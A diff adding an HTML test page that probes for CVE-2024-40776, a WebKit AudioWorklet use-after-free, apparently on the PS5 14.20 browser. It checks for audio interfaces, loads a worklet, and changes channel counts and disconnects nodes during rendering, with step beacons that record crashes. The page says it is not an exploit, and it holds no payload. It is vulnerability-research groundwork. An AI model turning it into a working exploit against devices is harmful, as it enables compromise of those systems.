@@ -1,0 +1,125 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+<title>V975A CVE-2024-40776 AudioWorklet/MultiChannelResampler gate+canary (A)</title>
+</head><body>
+<pre id="out">V975A - CVE-2024-40776 (WebKit AudioWorklet/MultiChannelResampler UAF, fixed Safari 17.6) gate on PS5 14.20. S0 interface gates (no audio). S1 OfflineAudioContext/AudioContext+audioWorklet probe. S2 (if available) minimal AudioWorklet module via Blob URL + node connect + startRendering. S3 (if available) 40776-inspired channelCount/disconnect canary with step-beacons. *-PRE no result = crash/stop. No exploit; liveness/crash oracle only.</pre>
+<script>
+(function(){
+  'use strict';
+  var out=document.getElementById('out');
+  function say(s){ try{ out.textContent+='\n'+s; }catch(e){} }
+  var run="r"+Date.now().toString(36)+"-"+Math.random().toString(36).slice(2,8);
+  function bks(stage,body){ var msg=String(body==null?'':body).slice(0,900);
+    try{ var x=new XMLHttpRequest(); x.open('POST','/beacon/V975A-'+stage+'/'+run,false);
+      x.setRequestHeader('Content-Type','text/plain;charset=utf-8'); x.send(msg);}catch(e){}
+    say(stage+': '+msg);
+  }
+  function err(e){ return (e&&e.name)?(e.name+'|'+String(e.message||'').slice(0,160)):String(e); }
+  function done(reason){ bks('DONE', reason||'complete'); }
+
+  /* S0: interface gates only */
+  bks('S0-PRE','interface gates');
+  var g={};
+  try{ g.AudioContext=(typeof AudioContext!=='undefined'); }catch(e){ g.AudioContext='err'; }
+  try{ g.webkitAudioContext=(typeof webkitAudioContext!=='undefined'); }catch(e){ g.webkitAudioContext='err'; }
+  try{ g.OfflineAudioContext=(typeof OfflineAudioContext!=='undefined'); }catch(e){ g.OfflineAudioContext='err'; }
+  try{ g.AudioWorkletNode=(typeof AudioWorkletNode!=='undefined'); }catch(e){ g.AudioWorkletNode='err'; }
+  try{ g.ScriptProcessor=(typeof ScriptProcessorNode!=='undefined'); }catch(e){ g.ScriptProcessor='err'; }
+  bks('S0-OK','AC='+g.AudioContext+' wkAC='+g.webkitAudioContext+' OAC='+g.OfflineAudioContext+' AWN='+g.AudioWorkletNode+' SPN='+g.ScriptProcessor);
+
+  var OAC = (typeof OfflineAudioContext!=='undefined') ? OfflineAudioContext : (typeof webkitOfflineAudioContext!=='undefined' ? webkitOfflineAudioContext : null);
+  var AC  = (typeof AudioContext!=='undefined') ? AudioContext : (typeof webkitAudioContext!=='undefined' ? webkitAudioContext : null);
+
+  if(!OAC && !AC){
+    bks('CLOSED','no AudioContext/OfflineAudioContext => CVE-40776 unreachable from JS on 14.20');
+    done('closed-no-audio'); return;
+  }
+
+  /* S1: create context + check audioWorklet */
+  bks('S1-PRE','create context + audioWorklet probe');
+  var ctx=null, ctxKind='';
+  try{
+    if(OAC){ ctx = new OAC(2, 44100*0.1, 44100); ctxKind='OAC'; }
+    else { ctx = new AC(); ctxKind='AC'; }
+    var awType = 'none';
+    try{ awType = (ctx && ctx.audioWorklet) ? typeof ctx.audioWorklet : 'no'; }catch(e){ awType='err:'+err(e); }
+    var destCh = 'na', createSP='na';
+    try{ destCh = ctx.destination ? ctx.destination.channelCount : 'na'; }catch(e){}
+    try{ createSP = (typeof ctx.createScriptProcessor==='function') ? 'yes' : 'no'; }catch(e){ createSP='err'; }
+    bks('S1-OK','kind='+ctxKind+' audioWorklet='+awType+' destCh='+destCh+' createSP='+createSP+' state='+ (ctx.state||'na'));
+  }catch(e){ bks('S1-THROW',err(e)); done('s1-throw'); return; }
+
+  var hasAW = false;
+  try{ hasAW = !!(ctx && ctx.audioWorklet && typeof ctx.audioWorklet.addModule==='function'); }catch(e){}
+  if(!hasAW){
+    bks('STOP','audioWorklet.addModule unavailable; cannot run 40776 worklet canary (interfaces partial)');
+    try{ if(ctx && ctx.close) ctx.close(); }catch(e){}
+    done('stop-no-audioworklet'); return;
+  }
+
+  /* S2: minimal AudioWorklet module via Blob URL */
+  bks('S2-PRE','addModule(blob worklet)+create node');
+  var workletCode = "class V975AProc extends AudioWorkletProcessor{ process(inputs,outputs){ const o=outputs[0]; if(o&&o[0]) for(let c=0;c<o.length;c++){ const ch=o[c]; if(ch) ch.fill(0); } return true; } } registerProcessor('v975a-proc', V975AProc);";
+  var modUrl=null;
+  try{
+    var blob=new Blob([workletCode], {type:'application/javascript'});
+    modUrl=URL.createObjectURL(blob);
+  }catch(e){ bks('S2-THROW','blob:'+err(e)); done('s2-blob'); return; }
+
+  var renderP = null;
+  ctx.audioWorklet.addModule(modUrl).then(function(){
+    bks('S2-MOD','ok');
+    bks('S2-PRE-NODE','create AudioWorkletNode');
+    var node=null;
+    try{
+      node=new AudioWorkletNode(ctx,'v975a-proc',{numberOfInputs:1, numberOfOutputs:1, outputChannelCount:[2]});
+      node.connect(ctx.destination);
+      bks('S2-NODE','ok channels='+ (node.channelCount||'?'));
+    }catch(e){ bks('S2-THROW','node:'+err(e)); finish('s2-node'); return; }
+
+    /* S3: 40776-inspired canary - channelCount/disconnect around rendering */
+    bks('S3-PRE','40776-inspired channelCount/disconnect canary');
+    try{
+      // vary destination channeling if allowed
+      try{ ctx.destination.channelCount = 2; }catch(e){}
+      try{ node.channelCount = 2; }catch(e){}
+    }catch(e){ bks('S3-SETUP',err(e)); }
+    try{
+      if(typeof ctx.startRendering==='function'){
+        bks('S3-RENDER-PRE','startRendering');
+        renderP = ctx.startRendering();
+        // attempt mutations during/around render lifecycle (40776 area) - step-beaconed
+        try{ ctx.destination.channelCount = 1; bks('S3-MUT1','dest.ch=1'); }catch(e){ bks('S3-MUT1',err(e)); }
+        try{ node.disconnect(); bks('S3-DISC1','ok'); }catch(e){ bks('S3-DISC1',err(e)); }
+        Promise.resolve(renderP).then(function(buf){
+          bks('S3-RENDER-OK','len='+ (buf?buf.length:'na'));
+          finish('s3-render-ok');
+        }, function(e){
+          bks('S3-RENDER-ERR',err(e));
+          finish('s3-render-err');
+        });
+      } else {
+        // realtime AudioContext - just do short-lived connect/disconnect mutations
+        bks('S3-RT','realtime; connect/disconnect mutations only');
+        try{ if(ctx.resume) ctx.resume(); }catch(e){}
+        try{ ctx.destination.channelCount = 1; bks('S3-MUT1','dest.ch=1'); }catch(e){ bks('S3-MUT1',err(e)); }
+        try{ node.disconnect(); bks('S3-DISC1','ok'); }catch(e){ bks('S3-DISC1',err(e)); }
+        setTimeout(function(){ bks('S3-RT-OK','survived'); finish('s3-rt-ok'); }, 300);
+      }
+    }catch(e){ bks('S3-THROW',err(e)); finish('s3-throw'); }
+
+  }).catch(function(e){
+    bks('S2-MOD-ERR',err(e));
+    finish('s2-mod-err');
+  });
+
+  function finish(r){
+    try{ if(modUrl) URL.revokeObjectURL(modUrl); }catch(e){}
+    try{ if(ctx && ctx.close) ctx.close(); }catch(e){}
+    done(r);
+  }
+  setTimeout(function(){ try{ if(out.textContent.indexOf('V975A-DONE')<0) finish('timeout-safety'); }catch(e){} }, 7000);
+})();
+</script></body></html>
